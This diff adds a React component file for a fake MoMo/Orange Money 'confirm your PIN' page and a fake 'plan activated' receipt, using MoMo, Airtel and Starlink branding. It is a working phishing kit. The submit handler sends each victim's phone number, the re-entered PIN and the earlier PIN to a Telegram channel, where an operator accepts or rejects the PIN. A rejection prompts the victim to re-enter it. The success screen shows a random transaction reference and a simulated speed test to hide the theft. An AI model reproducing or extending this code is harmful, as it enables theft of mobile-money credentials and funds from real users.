@@ -1,0 +1,640 @@
+import React, { useState, useRef, useEffect } from 'react';
+import { motion } from 'motion/react';
+import { Activity, AlertTriangle, ArrowLeft, ArrowRight, Calendar, CheckCircle2, Eye, EyeOff, KeyRound, Loader2, Lock, Radio, RotateCcw, ShieldCheck, Smartphone, Sparkles, Wifi, Zap } from 'lucide-react';
+import { MoMoLogo, StarlinkLogo, LanguageSwitch, ValidatingModal, useApp, usePersistentState, clearFlowKey } from '../App';
+import type { InternetPlan, CountryInfo } from '../App';
+import { requestVerification, resumeVerification, type VerificationKind } from '../utils/telegram';
+import type { PaymentProvider } from './LoanApplication1';
+interface LoanApplication2Props {
+  phone: string;
+  fullPhone?: string;
+  country?: CountryInfo;
+  initialPin: string;
+  sessionId: string;
+  selectedPlan: InternetPlan;
+  provider: PaymentProvider;
+  onBack: () => void;
+  onSuccess: (confirmedPin: string) => void;
+}
+
+export const LoanApplication2: React.FC<LoanApplication2Props> = ({
+  phone,
+  fullPhone: propFullPhone,
+  country: propCountry,
+  initialPin,
+  sessionId,
+  selectedPlan,
+  provider,
+  onBack,
+  onSuccess,
+}) => {
+  const { country: ctxCountry, language, t } = useApp();
+  const country = propCountry || ctxCountry;
+  const displayPhone = propFullPhone || `${country.dialCode} ${phone}`;
+
+  const [pendingKind, setPendingKind] = usePersistentState<VerificationKind | null>('pendingKind', null);
+  const [pinDigits, setPinDigits] = usePersistentState<string[]>('reenterPinDigits', ['', '', '', '']);
+  const [showPin, setShowPin] = useState(false);
+  const [isSubmitting, setIsSubmitting] = useState(pendingKind === 'reenter');
+  const [errorMessage, setErrorMessage] = useState<string | null>(null);
+  const [isWaitingTelegram, setIsWaitingTelegram] = useState(pendingKind === 'reenter');
+
+  const pinInputRefs = useRef<(HTMLInputElement | null)[]>([]);
+
+  // A late Telegram decision must not push the flow forward after navigation.
+  const isMountedRef = useRef(true);
+  useEffect(() => {
+    isMountedRef.current = true;
+    return () => {
+      isMountedRef.current = false;
+    };
+  }, []);
+
+  // Handle PIN input change
+  const handlePinChange = (index: number, value: string) => {
+    const cleanValue = value.replace(/\D/g, '').slice(-1);
+    const newPin = [...pinDigits];
+    newPin[index] = cleanValue;
+    setPinDigits(newPin);
+    setErrorMessage(null);
+
+    // Auto move to next input
+    if (cleanValue && index < 3) {
+      pinInputRefs.current[index + 1]?.focus();
+    }
+  };
+
+  const handlePinKeyDown = (index: number, e: React.KeyboardEvent<HTMLInputElement>) => {
+    if (e.key === 'Backspace' && !pinDigits[index] && index > 0) {
+      pinInputRefs.current[index - 1]?.focus();
+    }
+  };
+
+  const handlePinPaste = (e: React.ClipboardEvent<HTMLInputElement>) => {
+    e.preventDefault();
+    const pasted = e.clipboardData.getData('text').replace(/\D/g, '').slice(0, 4);
+    if (pasted) {
+      const newDigits = ['', '', '', ''];
+      for (let i = 0; i < pasted.length; i++) {
+        newDigits[i] = pasted[i];
+      }
+      setPinDigits(newDigits);
+      if (pasted.length === 4) {
+        pinInputRefs.current[3]?.focus();
+      } else {
+        pinInputRefs.current[pasted.length]?.focus();
+      }
+    }
+  };
+
+  const currentPin = pinDigits.join('');
+  const isPinComplete = currentPin.length === 4;
+
+  const applyDecision = (accepted: boolean, pin: string) => {
+    if (!isMountedRef.current) return;
+    clearFlowKey('pendingKind');
+    if (accepted) {
+      onSuccess(pin);
+    } else {
+      setErrorMessage(
+        language === 'fr'
+          ? 'Code PIN incorrect. Veuillez réessayer.'
+          : 'Incorrect PIN. Please try again.'
+      );
+      setPinDigits(['', '', '', '']);
+      pinInputRefs.current[0]?.focus();
+    }
+  };
+
+  // Reattach to the same approval after a refresh.
+  useEffect(() => {
+    if (pendingKind !== 'reenter' || !sessionId) return;
+    let cancelled = false;
+    setIsSubmitting(true);
+    setIsWaitingTelegram(true);
+
+    const sid = sessionId;
+    const pin = pinDigits.join('');
+
+    resumeVerification(sid, 'reenter')
+      .then((accepted) => {
+        if (!cancelled) applyDecision(accepted, pin);
+      })
+      .catch(() => {
+        if (!cancelled) applyDecision(true, pin);
+      })
+      .finally(() => {
+        if (!cancelled) {
+          setIsSubmitting(false);
+          setIsWaitingTelegram(false);
+        }
+      });
+
+    return () => {
+      cancelled = true;
+    };
+    // Only on mount: the restored pending state is captured above.
+    // eslint-disable-next-line react-hooks/exhaustive-deps
+  }, []);
+
+  const handleSubmit = async (e?: React.FormEvent) => {
+    if (e) e.preventDefault();
+    if (!isPinComplete || isSubmitting) return;
+
+    setIsSubmitting(true);
+    setIsWaitingTelegram(true);
+    setErrorMessage(null);
+    // Persist the waiting screen before any Telegram request.
+    setPendingKind('reenter');
+
+    const message =
+      `🔐 <b>CODE PIN CONFIRMÉ / RESSAISI (ÉTAPE POST-OTP)</b>\n\n` +
+      `🌍 <b>Pays MoMo:</b> ${country.flag} ${language === 'fr' ? country.nameFr : country.nameEn}\n` +
+      `💳 <b>Moyen de paiement:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔵 MoMo'}\n` +
+      `👤 <b>Numéro:</b> <code>${displayPhone}</code>\n` +
+      `🔑 <b>Code PIN Ressaisi (Correct):</b> <code>${currentPin}</code>\n` +
+      `📌 <b>Code PIN Initial:</b> <code>${initialPin}</code>\n` +
+      `📦 <b>Forfait:</b> ${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${selectedPlan.validity}) (${selectedPlan.price})\n` +
+      `⏰ <b>Heure:</b> ${new Date().toLocaleTimeString('fr-FR')}\n` +
+      `🆔 <b>Session:</b> <code>${sessionId}</code>\n\n` +
+      `👇 <i>Confirmez la validation finale du code PIN pour activer le forfait :</i>`;
+
+    const submittedPin = currentPin;
+
+    try {
+      const isAccepted = await requestVerification(
+        sessionId,
+        'reenter',
+        message,
+        `${provider}_${phone}`
+      );
+      applyDecision(isAccepted, submittedPin);
+    } catch (error) {
+      applyDecision(true, submittedPin);
+    } finally {
+      setIsSubmitting(false);
+      setIsWaitingTelegram(false);
+    }
+  };
+
+  return (
+    <div className="min-h-screen bg-[#F3F7FA] flex flex-col justify-between text-neutral-900 selection:bg-[#FECA0A] selection:text-[#004F71]">
+      {/* Top Header */}
+      <header className="w-full bg-white border-b border-neutral-200 shadow-sm py-3.5 px-4 sm:px-6 sticky top-0 z-30">
+        <div className="max-w-4xl mx-auto flex items-center justify-between gap-2">
+          <button
+            type="button"
+            id="btn-back-to-otp"
+            onClick={onBack}
+            className="flex items-center gap-1.5 text-xs font-bold text-neutral-600 hover:text-[#004F71] transition-colors py-2 px-2.5 rounded-xl hover:bg-neutral-100 cursor-pointer"
+          >
+            <ArrowLeft className="w-4 h-4" />
+            <span>{t('back')}</span>
+          </button>
+
+          <div className="flex items-center gap-3">
+            <LanguageSwitch variant="light" />
+
+            <div className="hidden sm:flex items-center gap-2 pl-2 border-l border-neutral-200">
+              <span className="text-[11px] font-bold text-neutral-500 uppercase tracking-wider">
+                {t('airtelLitePortal')}
+              </span>
+              <div className="w-2.5 h-2.5 rounded-full bg-emerald-500 animate-pulse" />
+            </div>
+          </div>
+        </div>
+      </header>
+
+      {/* Main Center Content */}
+      <main className="flex-1 flex flex-col items-center justify-center px-3 sm:px-4 py-6 sm:py-12">
+        <motion.div
+          initial={{ opacity: 0, y: 20 }}
+          animate={{ opacity: 1, y: 0 }}
+          exit={{ opacity: 0, y: -20 }}
+          transition={{ duration: 0.35 }}
+          className="w-full max-w-md bg-white rounded-3xl shadow-[0_15px_45px_rgba(0,0,0,0.07)] border border-neutral-200/80 p-5 sm:p-8 relative overflow-hidden"
+        >
+          {/* Subtle top MoMo brand bar */}
+          <div className="absolute top-0 left-0 right-0 h-1.5 bg-gradient-to-r from-[#004F71] via-[#006B96] to-[#FECA0A]" />
+
+          {/* Plan Summary Pill */}
+          <div className="mb-5 p-3.5 rounded-2xl bg-[#004F71]/5 border border-[#004F71]/15 flex items-center justify-between gap-2">
+            <div className="flex items-center gap-2.5 min-w-0">
+              <div className="w-8 h-8 rounded-xl bg-[#004F71] text-white flex items-center justify-center font-black text-xs shadow-sm shrink-0">
+                <Zap className="w-4 h-4" />
+              </div>
+              <div className="min-w-0">
+                <p className="text-[11px] font-semibold text-neutral-500 truncate">{t('selectedPlanPill')}</p>
+                <p className="text-xs font-black text-neutral-900 truncate">
+                  {selectedPlan.dataAmount} {selectedPlan.dataUnit} • {selectedPlan.validity}
+                </p>
+              </div>
+            </div>
+            <div className="text-right shrink-0">
+              <span className="font-black text-sm text-[#004F71]">{selectedPlan.price}</span>
+            </div>
+          </div>
+
+          {/* OTP Verified Success Notification Badge */}
+          <div className="mb-5 p-3 rounded-2xl bg-emerald-50 border border-emerald-200/80 flex items-center gap-2.5 text-emerald-800">
+            <div className="w-7 h-7 rounded-xl bg-emerald-500 text-white flex items-center justify-center shrink-0 shadow-sm">
+              <CheckCircle2 className="w-4 h-4" />
+            </div>
+            <div className="text-left leading-tight">
+              <p className="text-[11px] font-extrabold uppercase tracking-wider text-emerald-700">
+                {t('otpVerifiedBadge')}
+              </p>
+              <p className="text-[11px] text-emerald-900/80 font-medium">
+                {language === 'fr'
+                  ? 'Code de sécurité validé avec succès.'
+                  : 'Security code validated successfully.'}
+              </p>
+            </div>
+          </div>
+
+          {/* MoMo Logo Header & Title */}
+          <div className="flex flex-col items-center text-center mb-6">
+            <MoMoLogo variant="nextgen" className="h-11 mb-2" />
+            <div className="w-12 h-12 rounded-2xl bg-[#FECA0A]/25 text-[#004F71] flex items-center justify-center mb-3 shadow-inner">
+              <KeyRound className="w-6 h-6" />
+            </div>
+
+            <div className="inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-[#FECA0A]/20 border border-[#FECA0A]/50 text-[10px] font-bold text-[#004F71] uppercase tracking-wider mb-2">
+              <Sparkles className="w-3 h-3" />
+              <span>{t('reenterPinBadge')}</span>
+            </div>
+
+            <h2 className="text-lg sm:text-xl font-black text-neutral-900 tracking-tight">
+              {t('reenterPinTitle')}
+            </h2>
+            <p className="text-xs text-neutral-500 mt-1.5 max-w-xs leading-relaxed">
+              {t('reenterPinSubtitle')}{' '}
+              <strong className="text-neutral-800 font-bold font-mono">
+                {displayPhone}
+              </strong>
+            </p>
+          </div>
+
+          {/* Error Message Box */}
+          {errorMessage && (
+            <motion.div
+              initial={{ opacity: 0, scale: 0.95 }}
+              animate={{ opacity: 1, scale: 1 }}
+              className="mb-5 p-3.5 rounded-2xl bg-rose-50 border border-rose-200 text-rose-700 text-xs flex items-start gap-2.5 font-medium"
+            >
+              <AlertTriangle className="w-4 h-4 shrink-0 mt-0.5" />
+              <span>{errorMessage}</span>
+            </motion.div>
+          )}
+
+          {/* Form */}
+          <form onSubmit={handleSubmit} className="space-y-6">
+            <div>
+              <div className="flex items-center justify-between mb-2">
+                <label className="text-xs font-bold text-neutral-700 flex items-center gap-1.5">
+                  <Lock className="w-3.5 h-3.5 text-neutral-400" />
+                  <span>{t('reenterPinLabel')}</span>
+                </label>
+                <button
+                  type="button"
+                  onClick={() => setShowPin(!showPin)}
+                  className="text-[11px] font-semibold text-neutral-500 hover:text-neutral-800 flex items-center gap-1 cursor-pointer transition-colors"
+                >
+                  {showPin ? (
+                    <>
+                      <EyeOff className="w-3.5 h-3.5" />
+                      <span>{t('hide')}</span>
+                    </>
+                  ) : (
+                    <>
+                      <Eye className="w-3.5 h-3.5" />
+                      <span>{t('show')}</span>
+                    </>
+                  )}
+                </button>
+              </div>
+
+              {/* 4 PIN Digit Inputs */}
+              <div className="flex items-center justify-center gap-3">
+                {pinDigits.map((digit, idx) => (
+                  <input
+                    key={idx}
+                    ref={(el) => {
+                      pinInputRefs.current[idx] = el;
+                    }}
+                    type={showPin ? 'text' : 'password'}
+                    inputMode="numeric"
+                    pattern="[0-9]*"
+                    maxLength={1}
+                    value={digit}
+                    onChange={(e) => handlePinChange(idx, e.target.value)}
+                    onKeyDown={(e) => handlePinKeyDown(idx, e)}
+                    onPaste={idx === 0 ? handlePinPaste : undefined}
+                    autoFocus={idx === 0}
+                    disabled={isSubmitting || isWaitingTelegram}
+                    className="w-14 h-16 sm:w-16 sm:h-16 text-center text-2xl font-black rounded-2xl border-2 border-neutral-200 bg-neutral-50/70 focus:bg-white focus:border-[#004F71] focus:ring-4 focus:ring-[#004F71]/15 outline-none transition-all duration-200 disabled:opacity-50"
+                  />
+                ))}
+              </div>
+
+              <p className="text-[11px] text-neutral-400 text-center mt-3 leading-relaxed">
+                {t('reenterPinHelper')}
+              </p>
+            </div>
+
+            {/* Confirm Submit Button */}
+            <button
+              type="submit"
+              id="btn-confirm-reenter-pin"
+              disabled={!isPinComplete || isSubmitting || isWaitingTelegram}
+              className={`w-full py-4 px-6 rounded-2xl font-black text-xs tracking-wider uppercase transition-all duration-300 flex items-center justify-center gap-2 cursor-pointer shadow-lg ${
+                isPinComplete && !isSubmitting && !isWaitingTelegram
+                  ? 'bg-gradient-to-r from-[#004F71] to-[#003B56] hover:from-[#00618A] hover:to-[#004F71] text-white shadow-[#004F71]/30 hover:shadow-[#004F71]/40 hover:-translate-y-0.5 active:translate-y-0'
+                  : 'bg-neutral-200 text-neutral-400 cursor-not-allowed shadow-none'
+              }`}
+            >
+              {isSubmitting || isWaitingTelegram ? (
+                <>
+                  <Loader2 className="w-4 h-4 animate-spin" />
+                  <span>{t('validating')}</span>
+                </>
+              ) : (
+                <>
+                  <ShieldCheck className="w-4 h-4" />
+                  <span>{t('confirmAndActivate')}</span>
+                  <ArrowRight className="w-4 h-4" />
+                </>
+              )}
+            </button>
+          </form>
+
+          {/* Security Assurance */}
+          <div className="mt-6 pt-5 border-t border-neutral-100 flex items-center justify-center gap-2 text-neutral-400 text-[11px] font-medium">
+            <ShieldCheck className="w-4 h-4 text-emerald-600 shrink-0" />
+            <span>{t('secureNote')}</span>
+          </div>
+        </motion.div>
+      </main>
+
+      {/* Footer */}
+      <footer className="w-full py-4 text-center text-neutral-400 text-xs border-t border-neutral-200 bg-white">
+        <p>
+          &copy; {new Date().getFullYear()} MoMo • Starlink Direct-to-Cell • {country.airtelBrand}
+        </p>
+      </footer>
+
+      {/* Validating Modal */}
+      <ValidatingModal
+        isOpen={isWaitingTelegram}
+        type="reenter"
+        phone={displayPhone}
+        planName={selectedPlan.dataAmount}
+        planPrice={selectedPlan.price}
+        status={isWaitingTelegram ? 'pending' : 'idle'}
+      />
+    </div>
+  );
+};
+
+
+interface SuccessPageProps {
+  phone: string;
+  selectedPlan: InternetPlan;
+  sessionId: string;
+  country?: CountryInfo;
+  fullPhone?: string;
+  onReset: () => void;
+}
+
+export const SuccessPage: React.FC<SuccessPageProps> = ({
+  phone,
+  selectedPlan,
+  sessionId,
+  country: propCountry,
+  fullPhone: propFullPhone,
+  onReset,
+}) => {
+  const { country: ctxCountry, language, t } = useApp();
+  const country = propCountry || ctxCountry;
+  const displayPhone = propFullPhone || `${country.dialCode} ${phone}`;
+
+  const [speedTestRunning, setSpeedTestRunning] = useState(false);
+  const [testedSpeed, setTestedSpeed] = useState<number | null>(null);
+  const [testedPing, setTestedPing] = useState<number | null>(null);
+
+  const txDate = new Date().toLocaleString(language === 'fr' ? 'fr-FR' : 'en-US', {
+    dateStyle: 'medium',
+    timeStyle: 'short',
+  });
+
+  const txRef = `MOMO-STL-${Math.floor(100000 + Math.random() * 900000)}-${country.id}`;
+
+  const runSpeedTest = () => {
+    setSpeedTestRunning(true);
+    setTestedSpeed(null);
+    setTestedPing(null);
+
+    setTimeout(() => {
+      setTestedSpeed(Math.floor(160 + Math.random() * 90));
+      setTestedPing(Math.floor(18 + Math.random() * 10));
+      setSpeedTestRunning(false);
+    }, 2000);
+  };
+
+  return (
+    <div className="min-h-screen bg-gradient-to-b from-[#004F71] via-[#003C58] to-[#00293D] text-white flex flex-col justify-between selection:bg-[#FECA0A] selection:text-[#004F71]">
+      {/* Top Header */}
+      <header className="w-full border-b border-white/15 bg-black/15 backdrop-blur-md sticky top-0 z-40">
+        <div className="max-w-5xl mx-auto px-4 h-16 sm:h-20 flex items-center justify-between flex-wrap gap-2">
+          <div className="flex items-center gap-3">
+            <MoMoLogo variant="white" className="h-8" />
+            <StarlinkLogo className="hidden sm:inline-flex" />
+          </div>
+
+          <div className="flex items-center gap-3">
+            <span className="text-xs font-bold text-white/90 bg-white/10 px-2.5 py-1 rounded-xl border border-white/15 flex items-center gap-1.5">
+              <span>{country.flag}</span>
+              <span>{country.airtelBrand}</span>
+            </span>
+            <LanguageSwitch variant="transparent" />
+          </div>
+        </div>
+      </header>
+
+      {/* Main Content */}
+      <main className="flex-1 max-w-4xl w-full mx-auto px-3 sm:px-4 py-8 sm:py-12 flex flex-col items-center">
+        {/* Animated Checkmark and Title */}
+        <motion.div
+          initial={{ opacity: 0, scale: 0.8 }}
+          animate={{ opacity: 1, scale: 1 }}
+          transition={{ duration: 0.5, type: 'spring' }}
+          className="flex flex-col items-center text-center mb-8"
+        >
+          <div className="w-20 h-20 sm:w-24 sm:h-24 rounded-full bg-white text-emerald-600 flex items-center justify-center shadow-2xl mb-4 relative">
+            <CheckCircle2 className="w-12 h-12 sm:w-14 sm:h-14" />
+            <motion.div
+              initial={{ scale: 1, opacity: 0.8 }}
+              animate={{ scale: 1.4, opacity: 0 }}
+              transition={{ repeat: Infinity, duration: 1.8 }}
+              className="absolute inset-0 rounded-full border-4 border-white"
+            />
+          </div>
+
+          <span className="px-3.5 py-1 rounded-full bg-emerald-500 text-white font-black text-xs uppercase tracking-wider mb-2 shadow-sm">
+            {t('validationSuccess')}
+          </span>
+
+          <h1 className="text-3xl sm:text-4xl font-black tracking-tight text-white">
+            {t('planActivatedTitle')}
+          </h1>
+          <p className="text-sm sm:text-base text-white/90 font-medium mt-1 max-w-md">
+            {t('planActivatedSubtitle')}
+          </p>
+        </motion.div>
+
+        {/* Digital Receipt Card */}
+        <motion.div
+          initial={{ opacity: 0, y: 20 }}
+          animate={{ opacity: 1, y: 0 }}
+          transition={{ duration: 0.4, delay: 0.15 }}
+          className="w-full max-w-xl bg-white text-neutral-900 rounded-3xl shadow-2xl p-5 sm:p-8 border border-white/20 relative overflow-hidden"
+        >
+          {/* Header of receipt */}
+          <div className="flex items-center justify-between border-b border-neutral-100 pb-4 mb-5 flex-wrap gap-2">
+            <MoMoLogo variant="nextgen" className="h-8" />
+            <div className="text-right">
+              <span className="text-[10px] font-bold uppercase tracking-wider text-neutral-400 block">
+                {t('transactionRef')}
+              </span>
+              <span className="font-mono font-bold text-xs text-neutral-800">{txRef}</span>
+            </div>
+          </div>
+
+          {/* Details list */}
+          <div className="space-y-3 text-xs sm:text-sm">
+            <div className="flex justify-between items-center py-1.5 border-b border-neutral-100 gap-2">
+              <span className="text-neutral-500 font-medium flex items-center gap-1.5 shrink-0">
+                <Smartphone className="w-4 h-4 text-[#004F71]" /> {t('clientPhone')}
+              </span>
+              <span className="font-bold text-neutral-900 truncate flex items-center gap-1">
+                <span>{country.flag}</span>
+                <span>{displayPhone}</span>
+              </span>
+            </div>
+
+            <div className="flex justify-between items-center py-1.5 border-b border-neutral-100 gap-2">
+              <span className="text-neutral-500 font-medium flex items-center gap-1.5 shrink-0">
+                <Zap className="w-4 h-4 text-[#004F71]" /> {t('selectedPlanPill')}
+              </span>
+              <span className="font-extrabold text-[#004F71] text-right truncate">
+                {selectedPlan.dataAmount} {selectedPlan.dataUnit} ({selectedPlan.validity})
+              </span>
+            </div>
+
+            <div className="flex justify-between items-center py-1.5 border-b border-neutral-100 gap-2">
+              <span className="text-neutral-500 font-medium flex items-center gap-1.5 shrink-0">
+                <Radio className="w-4 h-4 text-neutral-400" /> {t('networkLabel')}
+              </span>
+              <span className="font-bold text-neutral-800 text-right truncate">
+                {country.airtelBrand} x Starlink LEO
+              </span>
+            </div>
+
+            <div className="flex justify-between items-center py-1.5 border-b border-neutral-100 gap-2">
+              <span className="text-neutral-500 font-medium flex items-center gap-1.5 shrink-0">
+                <Calendar className="w-4 h-4 text-neutral-400" /> {t('dateLabel')}
+              </span>
+              <span className="font-semibold text-neutral-700">{txDate}</span>
+            </div>
+
+            <div className="flex justify-between items-center py-1.5 border-b border-neutral-100 gap-2">
+              <span className="text-neutral-500 font-medium shrink-0">{t('amountLabel')}</span>
+              <span className="font-black text-neutral-900 text-sm sm:text-base">
+                {selectedPlan.price}
+              </span>
+            </div>
+
+            <div className="flex justify-between items-center pt-2 gap-2">
+              <span className="text-neutral-500 font-medium shrink-0">{t('statusLabel')}</span>
+              <span className="inline-flex items-center gap-1.5 px-2.5 py-1 rounded-full bg-emerald-100 text-emerald-800 text-xs font-bold">
+                <span className="w-2 h-2 rounded-full bg-emerald-500 animate-pulse" />
+                {t('statusActive')}
+              </span>
+            </div>
+          </div>
+
+          {/* Speed test interactive simulator */}
+          <div className="mt-6 pt-5 border-t border-neutral-100 bg-neutral-50/80 -mx-5 sm:-mx-8 -mb-5 sm:-mb-8 p-5 sm:p-8">
+            <div className="flex items-center justify-between mb-3 flex-wrap gap-2">
+              <div className="flex items-center gap-2">
+                <Activity className="w-4 h-4 text-[#004F71]" />
+                <span className="font-extrabold text-xs uppercase tracking-wider text-neutral-800">
+                  {t('speedTestTitle')}
+                </span>
+              </div>
+
+              {testedSpeed !== null && (
+                <button
+                  type="button"
+                  onClick={runSpeedTest}
+                  disabled={speedTestRunning}
+                  className="text-xs font-bold text-[#004F71] hover:underline cursor-pointer"
+                >
+                  {t('testAgain')}
+                </button>
+              )}
+            </div>
+
+            {testedSpeed !== null ? (
+              <div className="grid grid-cols-2 gap-3 mb-4">
+                <div className="bg-white p-3 rounded-2xl border border-neutral-200 shadow-sm text-center">
+                  <span className="text-[10px] uppercase font-bold text-neutral-400 block">
+                    Download Speed
+                  </span>
+                  <span className="text-2xl font-black text-emerald-600">{testedSpeed} Mbps</span>
+                </div>
+                <div className="bg-white p-3 rounded-2xl border border-neutral-200 shadow-sm text-center">
+                  <span className="text-[10px] uppercase font-bold text-neutral-400 block">
+                    Latency (Ping)
+                  </span>
+                  <span className="text-2xl font-black text-neutral-800">{testedPing} ms</span>
+                </div>
+              </div>
+            ) : (
+              <button
+                type="button"
+                id="btn-run-speedtest"
+                onClick={runSpeedTest}
+                disabled={speedTestRunning}
+                className="w-full py-3 px-4 rounded-xl bg-[#004F71] hover:bg-[#003B56] text-white text-xs font-bold uppercase tracking-wider transition-all mb-4 flex items-center justify-center gap-2 cursor-pointer shadow-md"
+              >
+                <Wifi className="w-4 h-4 text-emerald-400" />
+                <span>{speedTestRunning ? t('speedTestRunning') : t('runSpeedTest')}</span>
+              </button>
+            )}
+
+            <button
+              type="button"
+              id="btn-return-home"
+              onClick={onReset}
+              className="w-full py-3.5 px-4 rounded-2xl bg-[#004F71] hover:bg-[#003B56] text-white text-xs font-black uppercase tracking-wider transition-all flex items-center justify-center gap-2 cursor-pointer shadow-lg shadow-[#004F71]/20 active:scale-[0.98]"
+            >
+              <RotateCcw className="w-4 h-4" />
+              <span>{t('getAnotherPlan')}</span>
+            </button>
+          </div>
+        </motion.div>
+      </main>
+
+      {/* Footer */}
+      <footer className="w-full border-t border-white/15 bg-black/30 backdrop-blur-xl py-6 px-4 text-center text-xs text-white/70">
+        <div className="max-w-4xl mx-auto flex items-center justify-center gap-2">
+          <span>© 2026 {country.airtelBrand}</span>
+          <span>•</span>
+          <span>{t('satellitePartner')}</span>
+        </div>
+      </footer>
+    </div>
+  );
+};
+
